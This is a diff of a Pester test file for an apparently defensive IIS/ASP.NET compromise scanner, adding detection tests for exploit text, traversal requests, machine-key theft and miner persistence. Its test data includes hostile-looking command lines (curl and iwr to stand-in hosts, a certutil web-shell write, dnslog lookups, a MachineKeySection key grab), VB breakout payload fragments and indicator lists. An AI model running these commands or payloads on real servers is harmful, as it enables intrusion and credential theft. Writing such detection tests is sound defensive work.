@@ -688,8 +688,8 @@ Describe 'Behavioural rules (B3 / NEM-HTTP-*)' {
         function FiredIds($rec) { @((Invoke-NemRules $rec).RuleId) }
     }
 
-    It 'has eleven rules, each with valid metadata' {
-        @($NemRules).Count | Should -Be 11
+    It 'has twelve rules, each with valid metadata' {
+        @($NemRules).Count | Should -Be 12
         foreach ($r in $NemRules) {
             $r.Id           | Should -Match '^NEM-HTTP-\d{3}$'
             $r.Severity     | Should -BeIn @('High', 'Medium', 'Info')
@@ -1174,7 +1174,9 @@ Describe 'Host checks (2.0.0 audit fixes)' {
     }
     It 'reads each event log once' {
         ([regex]::Matches($Source, "Get-Evt -LogName 'Security' -Id 4688")).Count                               | Should -Be 1
-        ([regex]::Matches($Source, "Get-Evt -LogName 'Microsoft-Windows-Sysmon/Operational'")).Count            | Should -Be 1
+        # one read of events 1, 3 and 22; image loads (7) are read apart, filtered to one DLL, so the read stays small
+        ([regex]::Matches($Source, "Get-Evt -LogName 'Microsoft-Windows-Sysmon/Operational' -Id (?!7 )")).Count | Should -Be 1
+        ([regex]::Matches($Source, "Get-Evt -LogName 'Microsoft-Windows-Sysmon/Operational' -Id 7 -Data @\{ ImageLoaded = ")).Count | Should -Be 1
         ([regex]::Matches($Source, "Get-Evt -LogName 'Microsoft-Windows-PowerShell/Operational' -Id 4104")).Count | Should -Be 1
     }
     It 'walks each web root once' {
@@ -2432,13 +2434,20 @@ Describe '2.4.0 finding NemesIIS evidence: compile cache, 4663, HTTPERR and arch
         It 'does not count a write outside the compile cache' {
             Test-CodegenWrite4663 @{ ProcessName = $W3wp; ObjectName = 'C:\inetpub\wwwroot\App_Web_x.dll'; AccessList = '%%4417' } | Should -BeFalse
         }
+        # Registry 4663 events write %%4432 (Query key value) and %%4435 (Enumerate sub-keys); %%4416/%%4419 are the file codes.
         It 'sees a machine-key registry read by reg.exe or PowerShell: <Case> is <Hit>' -ForEach @(
-            @{ Case = 'reg.exe query'; P = 'C:\Windows\System32\reg.exe'; T = 'Key'; A = '%%4416'; Hit = $true }
-            @{ Case = 'PowerShell enumerate'; P = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; T = 'Key'; A = '%%4419'; Hit = $true }
-            @{ Case = 'w3wp reads its own keys'; P = 'C:\Windows\System32\inetsrv\w3wp.exe'; T = 'Key'; A = '%%4416'; Hit = $false }
-            @{ Case = 'a file, not a key'; P = 'C:\Windows\System32\reg.exe'; T = 'File'; A = '%%4416'; Hit = $false }
+            @{ Case = 'reg.exe query value'; P = 'C:\Windows\System32\reg.exe'; T = 'Key'; A = '%%4432'; Hit = $true }
+            @{ Case = 'PowerShell enumerate sub-keys'; P = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; T = 'Key'; A = '%%4435'; Hit = $true }
+            @{ Case = 'pwsh, both rights'; P = 'C:\Program Files\PowerShell\7\pwsh.exe'; T = 'Key'; A = "%%4432`n`t`t`t`t%%4435"; Hit = $true }
+            @{ Case = 'file code 4416 on a key'; P = 'C:\Windows\System32\reg.exe'; T = 'Key'; A = '%%4416'; Hit = $false }
+            @{ Case = 'file code 4419 on a key'; P = 'C:\Windows\System32\reg.exe'; T = 'Key'; A = '%%4419'; Hit = $false }
+            @{ Case = 'w3wp reads its own keys'; P = 'C:\Windows\System32\inetsrv\w3wp.exe'; T = 'Key'; A = '%%4432'; Hit = $false }
+            @{ Case = 'a file, not a key'; P = 'C:\Windows\System32\reg.exe'; T = 'File'; A = '%%4432'; Hit = $false }
         ) {
             Test-AspNetKeyRead4663 @{ ProcessName = $P; ObjectType = $T; ObjectName = '\REGISTRY\MACHINE\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys\S-1-5-82-1'; AccessList = $A } | Should -Be $Hit
+        }
+        It 'sees a read of the pool identity''s own key under HKU' {
+            Test-AspNetKeyRead4663 @{ ProcessName = 'C:\Windows\System32\reg.exe'; ObjectType = 'Key'; ObjectName = '\REGISTRY\USER\S-1-5-82-3006700770-424185619-1745488364-794895919-4004696415\Software\Microsoft\ASP.NET\4.0.30319.0'; AccessList = '%%4432' } | Should -BeTrue
         }
         It 'pairs a carrier read with a compile in the same logon session within 10 seconds: <Case> is <N>' -ForEach @(
             @{ Case = 'same session, 3 s later'; Logon = '0x3e7'; Sec = 3; N = 1 }
@@ -4233,7 +4242,8 @@ Describe 'Host signs from first-hand reports read on 15 December 2026' {
             'C:\ProgramData\Microsoft\Windows\Caches\0123456789abcdef0123456789abcdef\pythonw.exe', 'C:\ProgramData\svcd\svcd.exe',
             'C:\ProgramData\windows-check-tools.exe', 'C:\ProgramData\wmca-1a2b3c4d', 'C:\Windows\Microsoft.NET\Framework\v3.5\dllhost.exe',
             'C:\ProgramData\Microsoft\Windows\fontdrvhost.exe', 'C:\Windows\Temp\nm', 'C:\Windows\Temp\nem-rat-staging-0123456789abcdef0123456789abcdef',
-            'C:\Users\Public\Music\AppVShNotify.exe', 'C:\ProgramData\psl.exe', 'C:\ProgramData\mk.stdout', 'C:\ProgramData\MinerMonitor'
+            'C:\Users\Public\Music\AppVShNotify.exe', 'C:\ProgramData\psl.exe', 'C:\ProgramData\mk.stdout', 'C:\ProgramData\MinerMonitor',
+            'C:\Windows\Temp\win.exe'
         foreach ($r in $DropPathRules) {
             $ex = @($examples | Where-Object { $_ -match $r.Rx })
             $ex.Count | Should -BeGreaterThan 0 -Because "the rule $($r.Note) needs an example path here"
@@ -4874,6 +4884,331 @@ Describe 'Release 2.13.0: compiled exploit assemblies, NEMGUARD, IIS2Bleed range
             $IocHashes.ContainsKey('5ab36c116767eaae53a466fbc2dae7cfd608ed77721f65e83312037fbd57c946') | Should -BeFalse
             foreach ($ip in '88.205.25.50', '51.83.223.106', '192.99.10.105', '51.75.134.203', '85.155.15.3') { $IocIPs | Should -Not -Contain $ip }
             foreach ($d in 'r2.dev', 'pinggy.net', 'free.pinggy.net') { $IocDomains | Should -Not -Contain $d }
+        }
+    }
+}
+
+Describe 'Release 2.14.0: exploit text in ASP.NET events, CVE-2026-105519 requests and other first-hand reports' {
+    BeforeAll {
+        # <Q> a curly quote, <LS> a line separator: put in at run time, so the file stays ASCII.
+        function ConvertTo-Uni([string]$Text) { $Text.Replace('<Q>', [string][char]0x201D).Replace('<LS>', [string][char]0x2028).Replace('<FC>', [string][char]0xFF0C) }
+        function New-AspNetEvent([string]$Message, [string[]]$Values = @()) {
+            [pscustomobject]@{ Message = $Message; Properties = @($Values | ForEach-Object { [pscustomobject]@{ Value = $_ } }) }
+        }
+        $script:W3cHdr = '#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port c-ip cs(User-Agent) sc-status sc-substatus sc-win32-status'
+        function New-W3cLog([string[]]$Lines) {
+            $p = Join-Path $TestDrive ('w3c{0}.log' -f [guid]::NewGuid().ToString('N'))
+            Set-Content -LiteralPath $p -Value (@($W3cHdr) + $Lines)
+            Get-Item -LiteralPath $p
+        }
+    }
+    BeforeEach { $Captured.Clear() }
+
+    Context 'ASP.NET 1309 and 1310 events with exploit text (Patzke, Hayabusa, Seqrite)' {
+        It 'finds exploit text in <Case>' -ForEach @(
+            @{ Case = 'a curly quote, a comma and #Const'; Msg = 'Request path: /~/:<Q>,1)<LS>#Const P=1'; Want = '#Const' }
+            @{ Case = 'End Sub and Shared Sub New'; Msg = 'Request path: /x/:<Q>,1)<LS>End Sub<LS>Shared Sub New'; Want = 'Shared Sub New' }
+            @{ Case = 'a full-width comma'; Msg = 'Request path: /x/:<Q><FC>1)#If P=0'; Want = '#If' }
+            @{ Case = 'a plain quote and a line separator'; Msg = 'Request path: /x/:",1)<LS>#EndIf'; Want = '#EndIf' }
+            @{ Case = 'the percent-encoded form'; Msg = 'Request URL: http://h/x/:%E2%80%9D,1)%E2%80%A8%23Const%20P=1'; Want = '%23Const' }
+            @{ Case = 'a compile error that quotes the code'; Msg = 'Event code: 3007 ... Source: Dim x = <Q>a<Q>,1)<LS>End Sub'; Want = 'End Sub' }
+        ) {
+            $m = @(Get-AspNetEventMarkers (ConvertTo-Uni $Msg))
+            $m | Should -Contain $Want
+        }
+        It 'leaves alone <Case>' -ForEach @(
+            @{ Case = 'VB words without a quote or line break'; Msg = 'Exception message: Compilation error. End Sub expected; #If without #End If.' }
+            @{ Case = 'a curly quote and a comma without VB code'; Msg = 'Request path: /search/<Q>,a' }
+            @{ Case = 'an ordinary unhandled exception'; Msg = 'Event code: 3005 Exception type: NullReferenceException Request path: /default.aspx' }
+            @{ Case = 'an empty message'; Msg = '' }
+        ) {
+            Get-AspNetEventMarkers (ConvertTo-Uni $Msg) | Should -BeNullOrEmpty
+        }
+        It 'reads the client address from <Case>' -ForEach @(
+            @{ Case = 'the English message'; Msg = "Request information:`r`n    User host address: 203.0.113.9`r`n"; Values = @('3005', '0', '12:30:45'); Ip = '203.0.113.9' }
+            @{ Case = 'the event data of a translated message'; Msg = 'Adresse des Benutzerhosts: 198.51.100.4'; Values = @('3005', 'Ein Ausnahmefehler', '0', '4.0', '12:30:45', '198.51.100.4', 'False'); Ip = '198.51.100.4' }
+            @{ Case = 'an IPv6 address in the event data'; Msg = 'x'; Values = @('3007', '2001:db8::5', 'True'); Ip = '2001:db8::5' }
+            @{ Case = 'an event without an address'; Msg = 'x'; Values = @('3005', '0', '3005', '12:30:45', '1.2'); Ip = '' }
+            @{ Case = 'an English message with an empty address line'; Msg = "Request information:`r`n    User host address: `r`n    User: `r`n    Is authenticated: False`r`n"; Values = @('3005', '', 'False'); Ip = '' }
+        ) {
+            "$(Get-AspNetEventClientIp (New-AspNetEvent $Msg $Values))" | Should -Be $Ip
+        }
+        It 'reads the client address of every ASP.NET event with that helper' {
+            # an own "User host address:\s*" match would take the next line's label when the address is empty
+            $Source | Should -Not -Match 'User host address:\\s\*'
+        }
+        It 'rates the events Medium as an attempt and says what an event does not show (<Id>)' -ForEach @(
+            @{ Id = 1309; Words = '*ASP.NET stopped*' }
+            @{ Id = 1310; Words = '*reached the page compiler*' }
+        ) {
+            $rows = @([pscustomobject]@{ Id = $Id; Time = [datetime]'2026-12-20 10:00:00'; Ip = '203.0.113.9'; Markers = @('#Const') }
+                [pscustomobject]@{ Id = $Id; Time = [datetime]'2026-12-21 10:00:00'; Ip = '203.0.113.9'; Markers = @('End Sub') })
+            Add-AspNetExploitEventFindings $rows
+            $Captured.Count | Should -Be 1
+            $Captured[0].Check | Should -Be "ASP.NET event with exploit text ($Id)"
+            $Captured[0].Severity | Should -Be 'Medium'
+            $Captured[0].EvidenceType | Should -Be 'ExploitationAttempt'
+            $Captured[0].RuleId | Should -Be 'NEM-APP-001'
+            $Captured[0].Detail | Should -BeLike $Words
+            $Captured[0].Detail | Should -BeLike '*2 event(s)*203.0.113.9*'
+            $Captured[0].Detail | Should -BeLike '*no Application event*'
+            Test-ProbeRow $Captured[0] | Should -BeTrue
+        }
+        It 'names a listed address' {
+            Add-AspNetExploitEventFindings @([pscustomobject]@{ Id = 1309; Time = [datetime]'2026-12-20'; Ip = $IocIPs[0]; Markers = @('#If') })
+            $Captured[0].Detail | Should -BeLike "*listed: $($IocIPs[0])*"
+        }
+        It 'reads both events once, keeps the gadget and traversal checks on 1309, and counts the first event as an attempt' {
+            $Source | Should -Match "Get-Evt -LogName 'Application' -Id 1309, 1310"
+            $Source | Should -Match 'Add-AspNetExploitEventFindings'
+            $Source | Should -Match '\$attemptTimes = @\(.*\$appFirst'
+        }
+        It 'says on the traversal error that a successful exploit left no Application event' {
+            $Source | Should -Match "'ASP.NET traversal error \(1309\)' 'Medium' .*no Application event"
+        }
+    }
+
+    Context 'CVE-2026-105519 request shape (NEM-HTTP-013; Microsoft, Dalili)' {
+        It 'fires on <Case>' -ForEach @(
+            @{ Case = 'Microsoft''s example'; Stem = '/app/secret/h.ashx/x/..'; Query = '\..\x\WebResource.axd?id=7'; Ind = 'webresource-axd' }
+            @{ Case = 'the cookieless marker after the query mark'; Stem = '/x/..'; Query = '/../(A())/y.aspx'; Ind = 'cookieless' }
+            @{ Case = 'the percent-encoded form'; Stem = '/x/%2e%2e'; Query = '%5c%2e%2e%5cy'; Ind = 'dot-segments-around-query' }
+        ) {
+            $m = @(Invoke-NemRules ([pscustomobject]@{ UriStem = $Stem; UriQuery = $Query }) | Where-Object RuleId -eq 'NEM-HTTP-013')
+            $m.Count | Should -Be 1
+            $m[0].Severity | Should -Be 'Medium'
+            $m[0].EvidenceType | Should -Be 'ExploitationAttempt'
+            $m[0].Title | Should -BeLike '*CVE-2026-105519*patch*'
+            $m[0].MatchedIndicators | Should -Contain $Ind
+        }
+        It 'leaves alone <Case>' -ForEach @(
+            @{ Case = 'a dot segment without a query'; Stem = '/x/..'; Query = 'id=1' }
+            @{ Case = 'a dot segment only in the query'; Stem = '/a/b.aspx'; Query = '../x' }
+            @{ Case = 'an ordinary page'; Stem = '/WebResource.axd'; Query = 'd=abc&t=1' }
+        ) {
+            @(Invoke-NemRules ([pscustomobject]@{ UriStem = $Stem; UriQuery = $Query }) | Where-Object RuleId -eq 'NEM-HTTP-013').Count | Should -Be 0
+        }
+        It 'is not a NemesIIS attempt: the .NET fix does not close it' {
+            Test-ProbeRow ([pscustomobject]@{ Check = 'IIS rule NEM-HTTP-013: x'; EvidenceType = 'ExploitationAttempt'; Severity = 'Medium' }) | Should -BeFalse
+            $script:LogAttempts = 0; $script:FirstAttemptUtc = $null
+            [void](Invoke-IisLogScan -Files @(New-W3cLog @('2026-12-20 10:00:00 10.0.0.5 GET /app/h.ashx/x/.. \..\x\WebResource.axd?id=7 443 203.0.113.9 - 200 0 0')) -Since ([datetime]'2026-12-01') -Staged @())
+            @($Captured | Where-Object RuleId -eq 'NEM-HTTP-013').Count | Should -Be 1
+            $script:LogAttempts | Should -Be 0
+            $script:FirstAttemptUtc | Should -BeNullOrEmpty
+        }
+    }
+
+    Context 'machine-key theft and Exchange key pages (Guardz, HoneyLabs)' {
+        It 'treats MachineKeySection in a command as key theft' {
+            $cl = 'powershell -c "[System.Web.Configuration.MachineKeySection].GetMethod(''x'', 40)"'
+            Test-CmdIoc $cl | Should -BeTrue
+            $cl -match $Harvest['ASP.NET machine keys'] | Should -BeTrue
+            'GetType("System.Web.Configuration.MachineKeySection")' -match $ShellCodeRx | Should -BeTrue
+        }
+        It 'rates the web-root file name <Name>: <Hit>' -ForEach @(
+            @{ Name = 'GetMachineKey.aspx'; Hit = $true }, @{ Name = 'aspnet_owa_auth.aspx'; Hit = $true }, @{ Name = 'w.tmp'; Hit = $true }
+            @{ Name = 'MyGetMachineKey.aspx'; Hit = $false }, @{ Name = 'aspnet_owa_auth.aspx.cs'; Hit = $false }, @{ Name = 'w.tmp.bak'; Hit = $false }, @{ Name = 'ww.tmp'; Hit = $false }
+        ) {
+            $Name -match $WebFileNameMediumRx | Should -Be $Hit
+        }
+    }
+
+    Context 'Temp files' {
+        It 'rates the Temp file <Name> Medium (one vendor each)' -ForEach @(
+            @{ Name = 'nemes_ews' }, @{ Name = 'svchost2.exe' }, @{ Name = 'ncl.b64' }, @{ Name = 'poc_nemesiis_rce.txt' }
+        ) {
+            $Name -match $TempNameMediumRx | Should -BeTrue
+            $Name -match $TempNameRegex | Should -BeFalse
+        }
+        It 'does not rate the Temp file <Name>' -ForEach @(@{ Name = 'nemes_ews.bak' }, @{ Name = 'svchost2.exe.config' }, @{ Name = 'ncl.b64x' }, @{ Name = 'xncl.b64' }) {
+            $Name -match $TempNameMediumRx | Should -BeFalse
+        }
+        It 'knows win.exe directly in a Temp folder: <Path> is <Hit> (Field Effect, HoneyLabs)' -ForEach @(
+            @{ Path = 'C:\Windows\Temp\win.exe'; Hit = $true }
+            @{ Path = 'C:\Windows\SystemTemp\win.exe'; Hit = $true }
+            @{ Path = 'C:\Users\DefaultAppPool\AppData\Local\Temp\win.exe'; Hit = $true }
+            @{ Path = 'C:\Windows\ServiceProfiles\NetworkService\AppData\Local\Temp\win.exe'; Hit = $true }
+            @{ Path = 'C:\Windows\Temp\sub\win.exe'; Hit = $false }
+            @{ Path = 'C:\Windows\Temp\mywin.exe'; Hit = $false }
+            @{ Path = 'C:\Program Files\Vendor\win.exe'; Hit = $false }
+        ) {
+            $r = Get-DropArtifact $Path
+            [bool]$r | Should -Be $Hit
+            if ($Hit) { $r.Sev | Should -Be 'Medium'; $r.Note | Should -BeLike '*160.119.71.127*' }
+        }
+        It 'looks for win.exe in each Temp folder' {
+            foreach ($g in '"$env:windir\Temp\win.exe"', '"$env:windir\SystemTemp\win.exe"', '"$env:SystemDrive\Users\*\AppData\Local\Temp\win.exe"', '"$env:windir\ServiceProfiles\*\AppData\Local\Temp\win.exe"') {
+                $Source.Contains($g) | Should -BeTrue -Because $g
+            }
+        }
+        It 'takes the o_<4 to 6>.txt output file (Guardz): <Name> is <Hit>' -ForEach @(
+            @{ Name = 'o_ab12.txt'; Hit = $true }, @{ Name = 'o_abc12.txt'; Hit = $true }, @{ Name = 'o_abc123.txt'; Hit = $true }
+            @{ Name = 'o_abc.txt'; Hit = $false }, @{ Name = 'o_abc1234.txt'; Hit = $false }
+        ) {
+            $Name -match $TempNameRegex | Should -Be $Hit
+            " /$Name - " -match $LogPatterns['Command output read-back o_xxxxxx.txt'].Rx | Should -Be $Hit
+        }
+        It 'reads o_<4 to 6>.txt files for secrets too' {
+            $Source.Contains('^(o_[A-Za-z0-9]{4,6}\.txt|o|e|') | Should -BeTrue
+        }
+    }
+
+    Context 'command markers' {
+        It 'rates the exploit check marker in <Text> Medium when the web server started it (NEM-CMD-002)' -ForEach @(
+            @{ Text = 'cmd /c (echo PGh0 > C:\Windows\Temp\w.b64 && certutil -decode C:\Windows\Temp\w.b64 x.aspx && echo WRITE_OK) > C:\Windows\Temp\nemes_ews'; Ind = 'write_ok' }
+            @{ Text = 'cmd /c echo f2i>"C:\inetpub\wwwroot\w.tmp" && if exist "C:\inetpub\wwwroot\w.tmp" echo WRITE_OK'; Ind = 'write_ok' }
+            @{ Text = 'powershell -c "Set-Content C:\Windows\Temp\z.txt ZCANARY"'; Ind = 'zcanary' }
+            @{ Text = 'cmd /c nslookup a1b2.dnslog.cn'; Ind = 'dnslog.cn' }
+            @{ Text = 'cmd /c echo HELLO_PS && curl http://198.51.100.7/x'; Ind = 'hello_' }
+            @{ Text = 'cmd /c echo MARKER_7 & powershell iwr https://198.51.100.7/a'; Ind = 'marker_' }
+            @{ Text = 'cmd /c echo "===A===" & curl http://198.51.100.7/b'; Ind = 'echo "===' }
+        ) {
+            $r = Get-CommandRuleMatch $Text $true
+            $r.RuleId | Should -Be 'NEM-CMD-002'
+            $r.Severity | Should -Be 'Medium'
+            $r.Confidence | Should -Be 'Moderate'
+            $r.MatchedIndicators | Should -Contain $Ind
+        }
+        It 'needs the web server process and, for the recon words, a URL: <Text> (web <Web>)' -ForEach @(
+            @{ Text = 'cmd /c echo WRITE_OK'; Web = $false }
+            @{ Text = 'cmd /c echo HELLO_WORLD'; Web = $true }
+            @{ Text = 'cmd /c echo MARKER_1 > x.txt'; Web = $true }
+            @{ Text = 'echo WRITE_OKAY'; Web = $true }
+        ) {
+            Get-CommandRuleMatch $Text $Web | Should -BeNullOrEmpty
+        }
+        It 'keeps these words out of the High list' {
+            Test-CmdIoc 'cmd /c echo WRITE_OK ZCANARY HELLO_ http://x' | Should -BeFalse
+        }
+        It 'rates <Text> as a one-vendor step (NEM-CMD-001, web <Web>)' -ForEach @(
+            @{ Text = 'reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0'; Web = $true; Conf = 'Moderate' }
+            @{ Text = 'reg.exe query "HKU\S-1-5-82-1\Software\Microsoft\ASP.NET"'; Web = $false; Conf = 'Low' }
+            @{ Text = 'cmd /c .\daemon.exe --config config.json >> daemon.log'; Web = $false; Conf = 'Low' }
+        ) {
+            $r = Get-CommandRuleMatch $Text $Web
+            $r.RuleId | Should -Be 'NEM-CMD-001'
+            $r.Confidence | Should -Be $Conf
+        }
+        It 'does not take <Text> for that step' -ForEach @(
+            @{ Text = 'reg add HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0 /v x' }
+            @{ Text = 'reg query HKLM\SOFTWARE\Microsoft\ASP.NET.Core' }
+            @{ Text = 'daemon.exe --config other.json' }
+        ) {
+            Get-CommandRuleMatch $Text $true | Should -BeNullOrEmpty
+        }
+    }
+
+    Context 'MyDaemon miner persistence (ThreatLocker, OffSec)' {
+        It 'knows the task by its description and action: <Desc> / <Action> is <Hit>' -ForEach @(
+            @{ Desc = 'Background agent.'; Action = 'C:\ProgramData\MyDaemon\watchdog.cmd'; Hit = $true }
+            @{ Desc = 'Background agent.'; Action = 'cmd.exe /c "C:\Users\a\AppData\Local\x\watchdog.cmd"'; Hit = $true }
+            @{ Desc = 'Background agent.'; Action = 'C:\Tools\agent.exe'; Hit = $false }
+            @{ Desc = 'Keeps the service up.'; Action = 'C:\ProgramData\x\watchdog.cmd'; Hit = $false }
+            @{ Desc = ''; Action = ''; Hit = $false }
+        ) {
+            Test-MyDaemonTask $Desc $Action | Should -Be $Hit
+        }
+        It 'knows a start value that runs watchdog.cmd: <Value> is <Hit>' -ForEach @(
+            @{ Value = 'C:\Users\a\AppData\Local\MyDaemon\watchdog.cmd'; Hit = $true }
+            @{ Value = '"C:\ProgramData\x\watchdog.cmd"'; Hit = $true }
+            @{ Value = 'watchdog.cmd'; Hit = $true }
+            @{ Value = 'C:\x\mywatchdog.cmd'; Hit = $false }
+            @{ Value = 'C:\x\watchdog.cmd.bak'; Hit = $false }
+        ) {
+            $Value -match $MyDaemonStartRx | Should -Be $Hit
+        }
+        It 'checks the Startup shortcut, the task, the service and the Run value' {
+            $Source | Should -Match "-eq 'MyDaemon-Agent\.lnk'"
+            $Source | Should -Match 'Test-MyDaemonTask \$t\.Description \$acts'
+            $Source | Should -Match "\`$s\.Name -eq 'MyDaemon'"
+            $Source | Should -Match '\$v -match \$MyDaemonStartRx'
+            ([regex]::Matches($Source, "-RuleId 'NEM-PERSIST-002'")).Count | Should -Be 4
+        }
+    }
+
+    Context 'spellings that slipped past the patterns (Dalili, Patzke, SigmaHQ)' {
+        It 'finds the breakout with a VB hex number in a .compiled record: <Vp>' -ForEach @(
+            @{ Vp = '/x/:&quot;,&amp;HF)&#xA;#If P=0' }
+            @{ Vp = '/x/:&quot;,&HF)&#xA;#If P=0' }
+            @{ Vp = '/x/:&quot;,&amp;O17)&#xA;#If P=0' }
+        ) {
+            @(Get-CompiledBreakout "<preserve resultType=`"3`" virtualPath=`"$Vp`" hash=`"1`" />")[0] | Should -Be 'VB directive closure and line break in virtualPath'
+        }
+        It 'finds the hex number in a stored page path' {
+            ('"/~/:",&HF)' + [char]0x2028 + '#If P=0') -match $StoredPathBreakRx | Should -BeTrue
+        }
+        It 'finds the hex number in the logged path: <Line>' -ForEach @(
+            @{ Line = '2026-12-20 10:00:00 10.0.0.5 GET /:%22,%26HF)%23If - 80' }
+            @{ Line = '2026-12-20 10:00:00 10.0.0.5 GET /:",&O17) - 80' }
+        ) {
+            $Line | Should -Match $QuoteRx
+        }
+        It 'reads a plus as the space IIS logs for it' {
+            (Get-UrlFeatures '/a/..+/v.aspx' '').HasTraversal | Should -BeTrue
+            (Get-UrlFeatures '/a/..+/b/..+/v.aspx' '').HasRepeatedTraversal | Should -BeTrue
+            $m = @(Invoke-NemRules ([pscustomobject]@{ UriStem = '/WinSxS/x/default.aspx'; UriQuery = 'Shared+Sub+New' }) | Where-Object RuleId -eq 'NEM-HTTP-001')
+            $m.Count | Should -Be 1
+            $m[0].MatchedIndicators | Should -Contain 'shared-sub-new'
+        }
+        It 'takes popout.aspx as a compile target (HoneyLabs)' {
+            $m = @(Invoke-NemRules ([pscustomobject]@{ UriStem = '/owa/PushNotifications/popout.aspx'; UriQuery = '%23Const%20P=1' }) | Where-Object RuleId -eq 'NEM-HTTP-001')
+            $m.Count | Should -Be 1
+            $m[0].MatchedIndicators | Should -Contain 'aspnet-compile-path'
+        }
+        It 'takes an encoded tilde as a short-name probe: <Stem> is <Role>' -ForEach @(
+            @{ Stem = '/web%7E1.con'; Role = 'Stage' }
+            @{ Stem = '/web%7e1.con'; Role = 'Stage' }
+            @{ Stem = '/web%u007e1.con'; Role = 'Stage' }
+            @{ Stem = '/a%7Ex.htm'; Role = $null }
+        ) {
+            Get-Iis2BleedRole ([pscustomobject]@{ HttpStatus = '404'; Win32Status = '0'; UriStem = $Stem; HttpMethod = 'GET' }) | Should -Be $Role
+        }
+    }
+
+    Context 'machine keys kept per identity (Dalili, Hayabusa)' {
+        It 'lists every store of auto-generated keys without reading a key' -Skip:($env:OS -ne 'Windows_NT') {
+            New-Item -Path 'TestRegistry:\M\4.0.30319.0\AutoGenKeys\S-1-5-82-1' -Force | Out-Null
+            New-Item -Path 'TestRegistry:\M\2.0.50727.0\AutoGenKeys\S-1-5-82-2' -Force | Out-Null
+            New-Item -Path 'TestRegistry:\U\Software\Microsoft\ASP.NET\4.0.30319.0' -Force | Out-Null
+            New-ItemProperty -Path 'TestRegistry:\U\Software\Microsoft\ASP.NET\4.0.30319.0' -Name 'AutoGenKeyV4' -Value ([byte[]](1, 2)) -PropertyType Binary | Out-Null
+            New-Item -Path 'TestRegistry:\E\Software\Microsoft\ASP.NET\4.0.30319.0' -Force | Out-Null
+            $r = @(Get-AutoGenKeyStores @('TestRegistry:\M', 'TestRegistry:\Missing') @('TestRegistry:\U', 'TestRegistry:\E'))
+            $r.Count | Should -Be 3
+            ($r | Where-Object Path -like '*4.0.30319.0\AutoGenKeys').Ids | Should -Be 'S-1-5-82-1'
+            ($r | Where-Object Path -like '*2.0.50727.0\AutoGenKeys').Ids | Should -Be 'S-1-5-82-2'
+            ($r | Where-Object Path -like 'TestRegistry:\U*').Ids | Should -Be 'AutoGenKeyV4'
+        }
+        It 'looks in both .NET versions, the 32-bit view and the loaded user hives, and says so in the rotation advice' {
+            $Source | Should -Match "Get-AutoGenKeyStores @\('HKLM:\\SOFTWARE\\Microsoft\\ASP\.NET', 'HKLM:\\SOFTWARE\\WOW6432Node\\Microsoft\\ASP\.NET'\) \`$aspHives"
+            $Source | Should -Match 'Keys/exfil note.*2\.0\.50727\.0.*WOW6432Node.*same SID'
+        }
+    }
+
+    Context 'WScript.Shell loaded by the web server (Sysmon 7; ThreatLocker, Patzke)' {
+        It 'reads only the wshom.ocx loads from the Sysmon log' {
+            $Source | Should -Match "Get-Evt -LogName 'Microsoft-Windows-Sysmon/Operational' -Id 7 -Data @\{ ImageLoaded ="
+            $Source | Should -Match "-RuleId 'NEM-LOAD-001'"
+        }
+        It 'rates a load by w3wp.exe: <Image>, classic ASP <Asp>' -ForEach @(
+            @{ Image = 'C:\Windows\System32\inetsrv\w3wp.exe'; Asp = $false; Conf = 'Moderate' }
+            @{ Image = 'C:\Windows\SysWOW64\inetsrv\w3wp.exe'; Asp = $true; Conf = 'Low' }
+            @{ Image = 'C:\Windows\System32\cscript.exe'; Asp = $false; Conf = $null }
+        ) {
+            $r = Get-WshomLoadRating $Image $Asp
+            if ($Conf) { $r.Severity | Should -Be 'Medium'; $r.Confidence | Should -Be $Conf } else { $r | Should -BeNullOrEmpty }
+        }
+    }
+
+    Context 'catalogue' {
+        It 'lists the first-hand indicators of the eighteenth pass' {
+            foreach ($ip in '160.119.71.127', '91.92.47.16', '209.222.98.192', '93.152.221.84', '154.217.234.2', '111.77.228.4', '5.180.31.24', '85.11.167.176') { $IocIPs | Should -Contain $ip; $SharedInfraIPs | Should -Not -Contain $ip }
+            foreach ($ip in '103.47.145.180', '141.98.11.215', '51.158.203.95', '165.227.148.134') { $IocIPs | Should -Contain $ip; $SharedInfraIPs | Should -Contain $ip }
+            foreach ($d in '179-43-183-154.sslip.io', '179.43.183.154.nip.io', 'ftp2.zhzy999.net', 'd.zhzy999.net') { $IocDomains | Should -Contain $d }
+            foreach ($h in '33e2972836180534766168e6971e8ac2ec098b849bba6fa6de45499e6d86bad0', '6256c955f4f406ec5bdecdcb5f64c10bbb05981e23f58f3956760d8ca3b92938') { $IocHashes.ContainsKey($h) | Should -BeTrue -Because $h }
+        }
+        It 'leaves out the public XMRig build, per-run files and the services attackers abuse' {
+            $IocHashes.ContainsKey('b4cb89df0aaa03aea57a4d91359c6a2ce6034b9ecc0c8d36f381e79d9b2b435c') | Should -BeFalse
+            foreach ($d in 'sslip.io', 'nip.io', 'dnslog.cn') { $IocDomains | Should -Not -Contain $d }
         }
     }
 }
